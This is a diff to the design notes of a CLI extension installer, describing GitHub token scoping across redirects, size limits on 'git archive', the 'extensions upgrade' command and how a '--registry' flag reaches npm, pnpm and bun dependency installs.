+  first; npm reads both. `V1` and a bare `v` are refused, as in npm, and
+  `isExactVersion()` stays strict. Left as they were, and listed in the PR:
+  a pre-release bound's ceiling (`1 >=2.0.0-beta.1` is `<2.0.0` here and
+  `<2.0.0-0` in npm), a numeric part past 2^53, and a hyphen range whose end is a
+  pre-release on a partial.
+- **An unscoped name ending in `.tgz` is a file, so `npm:foo.tgz` and
+  `foo.tgz@1` are refused.** `npm:foo.tgz` was read as a package called
+  `foo.tgz`; npm refuses it ("aliases only work for registry deps") because
+  `foo.tgz` is a file spec, and the bare `foo.tgz` has always been a file here.
+  The rule is on the **name**, so `foo.tgz@1` -- which npm calls an invalid tag --
+  goes with it rather than leaving one spelling of the file as a package. A scoped
+  `@acme/foo.tgz` is a package, as in npm -- bare as well, so the `.tgz`-is-a-file
+  rule in the order above skips exactly `@scope/name` -- the first version skipped
+  anything starting with `@`, which made `@archive.tgz`, `@local/sub/art.tgz` and
+  `@acme\release.tgz`, files before, packages, and was narrowed by review -- which
+  is why the test is on an unscoped name. A whole spec ending in `.tgz` and with no
+  scheme (`pkg@b.tgz`) is still a path: npm reads that as the file `b.tgz`, and the
+  difference is left (a file called `name@1.0.0.tgz` is not unlikely). A **spec** ending in `.tgz` (`npm:a@b.tgz`) is
+  refused with the alias and source ones, as npm refuses it, rather than costing a
+  round trip to "No version of a matches". The message for a bare name says a file takes no `npm:` and no
+  version and names `./foo.tgz`; a spec is refused with the alias message.
 
 ### A git source: a tarball from GitHub, or an archive from `git` (SIG-996)
 
@@ -974,10 +1300,55 @@ fetched. `git.ts` is the fetch, `source.ts` the reading.
   header, which carries the commit (`git get-tar-commit-id` reads it) and is one
   request fewer; it rests on how GitHub builds an archive and this rests on a
   documented API, and the tar reader skips a global header on purpose. The cost is
-  two of an unauthenticated 60 an hour. No token is sent: credentials are the
-  follow-up SIG-1004 and SIG-1005 name, and a **private** repository goes over
-  `git+https://` or `git+ssh://`, which is what the 404 and the rate-limit
-  message say.
+  two of an unauthenticated 60 an hour, which a token lifts (the next entry).
+- **`github:` sends `GITHUB_TOKEN`, then `GH_TOKEN`, to `api.github.com` and nowhere
+  else, and says its name and never its value (SIG-1047).** It is what reads a
+  private repository and what lifts the limit, and it is read from the environment
+  when a fetch is made: nothing is recorded, so the record is the one an
+  unauthenticated install writes, and `upgrade` finds the token again in the same
+  place. A blank variable is none, and space or a line break around a value is
+  trimmed, as a token read from a file has one. A value with a space, a control
+  character or a non-ASCII character **inside** it is refused **by the variable's
+  name** before anything is sent, because what an engine says about a bad header can
+  quote it. **Where it
+  may go is decided per address and not per request:** with a token the redirects
+  are followed by `githubRequest()` one hop at a time (`redirect: 'manual'`, a
+  policy `timedFetch()` gained for this), and the header is built from each hop's
+  `origin`, which must be exactly `https://api.github.com`. So the tarball's redirect to
+  `codeload.github.com`, which is a signed address that needs none, and a lookalike
+  host or a port, get nothing; a same-origin redirect, which a renamed repository
+  answers with, keeps it; and `timedFetch()` already refuses a hop that is not
+  https before anything is sent. The alternative was `redirect: 'follow'` and the
+  runtime's rule about stripping `Authorization` across an origin, which is the
+  standard's and undici's today and is the one thing in the path of a secret this
+  would then not have said itself. **Once a hop has left the API's origin the token is
+  not put back** -- `api.github.com`, then elsewhere, then `api.github.com` again
+  is an unauthenticated request, so a host that is not GitHub cannot steer an
+  authenticated one. Six requests (five redirects) and then an error, under one
+  deadline for the chain (on `performance.now()`) and not one per hop. A failure is said of the address that
+  failed, redacted as any URL is, with a reason from a closed vocabulary -- the
+  error's `code` (`ENOTFOUND`), a timeout, or only that it failed -- and **no
+  `cause`**, with or without a token: what an engine says about a request is its
+  own text, and it quoted a header, a signed query and a path in spellings no
+  replacement of one address finds, which is why `githubRequest()` does not use
+  `unreachable()` as the npm and URL downloads do. The messages below follow the
+  request that was **answered**: an answer from the address a redirect led to is
+  `GitHub answered <status> for <repo>` and nothing more, since a CDN's 404 says
+  nothing about the repository and its 401 nothing about the token. An empty
+  `Location` is a redirect to the same address, as it is to `fetch`. Every message that
+  can follow a token names the variable (`the token in GITHUB_TOKEN`): 401 is "not
+  accepted", 404 "private and the token cannot read it", 403 and 429 either the
+  token's reach or its rate limit. Without a token the 404 and the rate limit say to
+  set `GITHUB_TOKEN`. A `git+https://` address is still the caller's credential
+  helper's to answer and is not given this token: it is GitHub's API token and
+  the installer does not hand it to `git`. The environment is another matter
+  and is left alone on purpose: `gitEnvironment()` starts from the caller's, so
+  `git`, a credential helper (`gh auth git-credential` reads exactly these) and a
+  package manager's install all inherit both variables, which is what a caller who
+  set them for a helper expects. GitHub Enterprise is not a `github:` host, so there is no
+  second origin to name. The tests assert the header on every request made and
+  stub `GITHUB_TOKEN` and `GH_TOKEN` away first, so a developer's own token is
+  neither sent by nor needed by the suite, and the one token in them is a fake.
 - **Everything else is `git init`, `git fetch --depth=1` and `git archive`, not
   `git clone`.** `git` is found by `which()`, and no `git` is a `CLIError` that
   says GitHub does not need it. Nothing is checked out, so nothing a repository
@@ -1063,16 +1434,38 @@ fetched. `git.ts` is the fetch, `source.ts` the reading.
   is a shell command that `upload-pack` runs instead of `pack-objects`, and a local
   fetch is served by the source repository's `upload-pack`. Git reads it from
   protected configuration only (the system, the user's and the command line, not
-  the repository's `.git/config`): measured with git 2.54, a hook in the source
-  repository did not fire. An older git is outside what this has tested.
-- **Known and left:** the size limit is checked after `git` has written the archive,
-  so a very large repository is bounded by the 180-second deadline and not by
-  `DOWNLOAD_MAX`; and `github:` resolves a short hash (GitHub's commits endpoint
-  does) where `git` cannot.
+  the repository's `.git/config`): measured with **git 2.54.0** (Apple Git-157), a hook
+  in the source repository did not fire, and `should not run a hook in the source
+  repository's own config` asserts it. That version is the limit of the claim and not
+  a minimum the installer checks: an older git is untested and nothing here says it is
+  safe. A machine whose git reads the key from a repository's own
+  config would run that hook as the installing user, so the test is the thing to
+  rerun on a git this has not seen. The test is skipped on Windows, where the hook is
+  a shell command it cannot write.
+- **The size limit is held while `git archive` writes (SIG-1047).** The archive is
+  read from `git`'s standard output and not from a file: `execFile()` counts the
+  bytes as they arrive (`encoding: 'buffer'`, `maxBuffer` the limit) and kills the
+  child at the first byte over, so a repository of any size costs a small multiple of
+  `limit` bytes of memory (the chunks, the buffer they are joined into, and the same
+  for standard error) and the time to write them. It used to be `--output=<file>` and a
+  `statSync()` afterwards, which is a disk as large as the tree and 180 seconds
+  of waiting for a repository that would be refused. The limit is
+  `DOWNLOAD_MAX`, exactly as for a download -- a tree of that many bytes is taken and one more is
+  refused, tested at both -- and `fetchGit()` takes it as a third parameter
+  so that a test need not write 128 MiB; `installExtension()` never passes one. Only
+  an `archive` whose **standard output** overflowed is the size message: the same
+  error code is raised for standard error, which is not the tree, and the cap on
+  every other command's output is not a statement about one.
+  One thing is **known and left:** `github:` resolves a short hash (GitHub's commits
+  endpoint does) where `git` cannot.
 - **The version is the full commit, and the package's own is not kept.** The
   record's `version` and its directory are the 40 (or 64) hex digits, which is
   what ticket SIG-996 asked for and what makes the same commit the same install.
-  `list` shows all of it. What is typed after the `#` is the record's
+  `list`'s table shows its first 12 digits and `--json` all of them (SIG-1047) -- the
+  forty in a column were wider than the rest of the table, and a program asks for
+  the commit in the JSON. A reinstall's `.1` is in the record's `path` and not its
+  `version`, so the table shows the same commit for both; a record that is not
+  git's, or whose version is not lowercase hex of a full commit, is shown as it is. What is typed after the `#` is the record's
   `source.ref`, so the record says both what was asked for and what it was. A
   reinstall of the same commit is `<sha>.1`, as for any version.
 - **`--integrity` is refused for a git source.** A digest of an archive that `git`
@@ -1089,6 +1482,12 @@ fetched. `git.ts` is the fetch, `source.ts` the reading.
   `git` prints is scrubbed too: it quotes the address, and for a `file:` URL it
   quotes the _path_, so the query is taken out of its output as text rather than
   by matching the address, which a test found leaking before this was written.
+  It is taken out in the spelling git decodes it to as well, **every address in
+  the output is redacted** (git prints where a redirect ended, and that is not
+  what was typed), a line is cut at 500 characters, and a `GITHUB_TOKEN` or
+  `GH_TOKEN` value a credential helper repeats is replaced (SIG-1047). **Not
+  done:** `dependencies.ts` republishes a package manager's output the same way
+  and does not take a token out of it; that is its own change.
 - **A repository that needs a build is refused, with a sentence that says why.**
   A clone is unbuilt source, nothing in it is run, and there is no build step: a
   package whose manifest names `./dist/extension.mjs` that the repository does not
@@ -1096,8 +1495,14 @@ fetched. `git.ts` is the fetch, `source.ts` the reading.
   is committed: nothing in it is built or run, so the repository has to commit the
   files the extension runs." (`UNBUILT`, said of that failure only.) A repository
   whose `dependencies` are not in it has them installed by SIG-997's dependency
-  step, as any package does, with install scripts still off. Not decided here: whether `sigil build` should be told to commit
-  `dist/`.
+  step, as any package does, with install scripts still off. **The docs recommend it, and the scaffold works against it
+  (SIG-1047):** `docs/extensions.md` says to commit `dist/` for a repository meant to be
+  installed from git, and `sigil new`'s own `.gitignore` lists `dist`, for an extension
+  as for any app, so a scaffolded extension is refused from git until that line is
+  taken out. Left alone, as the ticket said to unless it ignored `dist/`: it is
+  a follow-up whether the `--extension` scaffold should leave `dist` out of its
+  `.gitignore`, which weighs a committed build against a repository that
+  is also an app.
 - **Tested with `fetch` stubbed and `git` for real.** `timedFetch()` is https
   only, so a local HTTP server would have been a test of the stub rather than of
   the fetch; the GitHub half stubs `fetch` as the npm tests do. The `git` half runs
@@ -1106,3 +1511,162 @@ fetched. `git.ts` is the fetch, `source.ts` the reading.
   is written into the index with `update-index` so a platform that cannot make one
   can still test refusing one. The environment, the `GIT_DIR` strip and the ssh
   default are asserted on `gitEnvironment()` directly.
+
+### `extensions upgrade`: what each kind of record can be asked again (SIG-1035)
+
+`extensions upgrade [names...]` installs the newest version an installed extension's
+source has, and `upgradeExtension(mount, { dir })` is the same thing from code. No
+names means every installed record. It is **an install of the recorded source, under
+the recorded mount**, and not a second pipeline: `installExtension()` and
+`upgradeExtension()` share one body (`fetchAndInstall()`), so the checks, the
+scratch directory, the lock for the move and the record, and the rule that nothing
+is written until the new version is whole are the install's own. An upgrade that
+fails therefore leaves the installed version exactly where it was, which is
+asserted by reading the record and the mount's directory back.
+
+- **Each record kind says what it can be asked.** The record keeps less than the
+  install was given (SIG-1004: no credentials, no query), so what is possible
+  follows from what was kept:
+  - **npm**: the recorded `spec` is resolved again -- `foo@^1` finds the newest 1.x,
+    `foo` the newest `latest`, `foo@1.2.3` finds itself. Which registry is asked is
+    `upgradeRegistry()`'s, and it is the **one place** that chooses: today it answers
+    `undefined`, which is "today's configuration", because a record does not yet
+    say where its package came from. A record that remembers its registry is read
+    there and passed as `registry`, and nowhere else.
+  - **url**: fetched again **only when the recorded address is the whole one**. A
+    query is recorded as `?…` and a fragment as `#…`, and either (or any `…`) means
+    the address that was fetched is not the one in the record, so it is **skipped
+    with a line** telling the person to install it again from the address. Keeping
+    the query somewhere safe was the other answer the ticket named and is refused:
+    SIG-1004's rule is that nothing that carries a secret is on disk, and a second
+    place for it is the same file by another name.
+  - **git**: `parseSource(url + '#' + ref)`, so the address goes through the same
+    refusals it did on the way in. A `github:` address is whole and is fetched again;
+    a `git+…` address whose query was redacted cannot be, and is skipped like a URL.
+    A ref that **is** the installed commit (a full hash was typed) is already
+    current and nothing is asked of GitHub or git; a branch or a tag is resolved
+    again and moves to the commit it names now.
+  - **file**: the recorded absolute path is read again, as a tarball. A path that
+    has become a directory is refused rather than linked: an upgrade never changes
+    what kind of install a record is.
+  - **link**: skipped with a line. A directory used where it is is already its own
+    latest.
+- **A source installed with `--integrity` is skipped, not re-fetched.** The digest
+  names exact bytes, so asking again can only find the same bytes or a refusal, and
+  neither is an upgrade. The line says to install it again with the digest of the
+  version wanted. (An npm record has an integrity too, but it is the registry's, and
+  is not a pin.)
+- **"Current" is the version string being the same, asked as early as the source
+  allows.** npm compares the resolved version with the record's before downloading;
+  everything else compares after the manifest is read, which is the cheapest a URL
+  or a file can say. A package with no `version` is named by a hash of its bytes, so
+  for it a different version is different bytes. The same version with different
+  bytes is the publisher's to avoid, as it is for npm, and is not seen.
+- **The lock is taken for the move and the record, and the record is checked to be
+  the one the upgrade started from.** The lock is not renewed, so nothing slow runs
+  under it: the download, the extraction and the dependency step are all before it,
+  exactly as for an install. What changes is the question asked inside it. An install
+  asks whether the name is another package's (`assertFree()`); an upgrade asks
+  whether `extension.json` is byte-for-byte the record it read (`assertUnchanged()`),
+  because the alternative is an `uninstall` that finished while the bytes were
+  arriving being undone by an upgrade that writes a fresh record. It is refused, and
+  says so. Two upgrades of one mount race the same way and the second one loses.
+- **A package that renamed itself is a different extension.** The mount is the
+  record's and the new `package.json`'s `name` has to be the record's `name`; one
+  that is not is refused with the instruction to remove the old one and install the
+  new one, where an install would offer `--force`, which an upgrade has no flag for.
+- **An npm upgrade asks today's registry, and that is a known limit.** A record does not
+  say which registry it was resolved from, so a package installed with `--registry` or
+  `registry` is upgraded from the configuration of the environment the upgrade runs in --
+  and a public package of the same name could take the place of a private one. SIG-1021
+  records the registry, and its call goes in `upgradeRegistry()` and nowhere else.
+  `docs/installing-extensions.md` says the same.
+- **The recorded spec is read as `npm:<spec>`.** The prefix is always legal for an npm
+  record and keeps a spec such as `~tilde` (installed as `npm:~tilde --name word`) from
+  being read as a home directory on the way back in.
+- **A record whose files are gone is skipped, named or not.** There is nothing installed
+  to be current with; the line says to remove it and install it again.
+- **A skip is an answer and a failure is an error.** `upgradeExtension()` returns
+  `upgraded`, `current` or `skipped`, and throws a `CLIError` when the new version
+  cannot be installed. The command goes through every name it was given even after
+  one fails, prints `Could not upgrade <mount>: ...` on stderr for each, and ends with
+  one `N of M extensions could not be upgraded` and exit 1: an all-extensions upgrade
+  that stops at the first dead registry has upgraded nothing after it. A name that is
+  not installed is one of those failures.
+- **Not done.** `upgrade` has no `--json`, no `--registry` and no `--dry-run`; a
+  record whose files are gone is skipped rather than repaired; and a git record is fetched with `fetchGitHub()` and `fetchGit()` as the
+  install does, so it has the limits an install has.
+
+### A `--registry` flag on `extensions install` is the API option, and nothing more (SIG-1018)
+
+`--registry [url]` on `install` passes straight to `installExtension({ registry })`.
+Nothing about it is the flag's own: the ranking, the validation and the refusal text
+are `registryFor()`'s, so the command has no second rule to keep in step.
+
+- **It outranks the scoped variable, as the option does.** npm lets a scoped setting
+  beat `--registry`; SIG-1005 put the option first and a flag is the option said at
+  a prompt. Somebody who typed where to look has said where, and a variable left in
+  their shell by something else is the worse surprise. (A decision to confirm.)
+- **It is the registry for the package being installed and for its dependencies**
+  (SIG-1051), which is the `registry` option's own rule and not the flag's: see the
+  section below.
+- **A path or a URL is never asked of a registry, so the flag is not read for the package
+  itself**, the rule a bad `npm_config_registry` already follows: it is not read where
+  nothing would use it. It is read where something does, and since SIG-1051 that includes
+  the dependency install of **any** source: a bad one is refused there, so for a path or a
+  URL its validity depends on whether the package has dependencies to install -- the one
+  place it is not read is a package with none, which is accepted and ignored.
+- **A value the flag was given is validated by the same function as the option**,
+  and the message names `the registry option (--registry)` -- one label for both,
+  since a code caller and a person at a prompt reach the same line, and a label per
+  caller would need the installer to be told who is asking. It never echoes the
+  value. `--registry=` is a value (`''`) and is refused as not a URL, where an
+  empty **variable** is read as unset: a flag somebody typed is not a variable left
+  blank. A bare `--registry` is `Missing value for option --registry`, as for every
+  option that takes one.
+- **Completion and help need nothing**: both are generated from the command's
+  options. The surface snapshot (`packages/cli/command-surface.json`) describes the
+  toolchain and holds no `extensions` command, so there is nothing to refresh.
+
+### A registry the caller named reaches the dependency install, and one the environment holds does not (SIG-1051)
+
+`installExtension({ registry })`, and so `--registry`, is handed on to
+`installDependencies()`, which puts it in the package manager's **environment**:
+`npm_config_registry` and `pnpm_config_registry`, with a trailing slash, for a package
+from **any** source -- a tarball, a URL or a git repository can depend on a private
+package as well as an npm name can.
+
+- **Only an explicit one.** A registry from `npm_config_registry`, `NPM_CONFIG_REGISTRY`
+  or a `.npmrc` is the manager's to read already, so nothing is passed for it and the
+  manager's own ranking (scoped settings, `.npmrc` layers) is untouched. What an explicit
+  one changes is the manager's `registry`, which is the general setting: a **scope's** own
+  `npm_config_@scope:registry` still decides that scope's dependencies **in npm**, where
+  `registryFor()` ranks the option above it for the package itself. That is npm's rule
+  said inside the child and not ours to override. (A decision to confirm.) pnpm 12 and bun
+  were found, in review, not to read a scoped registry from the environment at all, so
+  for them the explicit registry reaches the scope's dependencies too, unless a `.npmrc`
+  names one.
+- **Both spellings, because they were measured.** npm 11 and bun 1.4 read
+  `npm_config_registry`; **pnpm 12 ignores it** and reads `pnpm_config_registry` (and
+  `--registry`), against a local server that logged what it was asked. The caller's `BUN_CONFIG_REGISTRY`, which bun reads and which beat
+  the explicit one when left in place (found in review), is removed too, and so are yarn's
+  `YARN_REGISTRY` and `YARN_NPM_REGISTRY_SERVER`. Yarn classic was not
+  installed and is not measured: the ticket's premise that all four read
+  `npm_config_registry` held for three. The ones the caller's environment already has
+  under either name, in any case, are removed first, so which of two spellings wins is
+  not left to a manager.
+- **The environment and not an argument**, which would have been the same
+  `--registry=` for each. A `.cmd` is run through `cmd.exe` with the arguments joined
+  into one string, and a registry is a user's: `&` and `;` are legal in a URL path and are
+  not inert there. An environment value is not parsed by a shell.
+- **It is read only when a manager is going to run**, so `--registry` on a source with no
+  dependencies to install is still accepted and ignored, as the section above says.
+  A bad one fails there with `registryFor()`'s message, before the manager is started.
+- **The value carries no credential**, being `registryFor()`'s output: https, no userinfo, no
+  query. What the manager adds is its own: a token from a `.npmrc` for the host it keys (npm,
+  pnpm), or from `NPM_CONFIG_TOKEN` in the environment, which bun sends to whatever registry
+  it was told (measured, in review) -- and that last one is as true of a registry the
+  environment names. A path is kept, so a token **in a path** is echoed in the manager's
+  error output, which is what the docs' 'keep a token out of it' is about.
+- Covered by `should tell the package manager the registry that was named` and its siblings in
+  `test/extensions/install/dependencies.test.ts`.
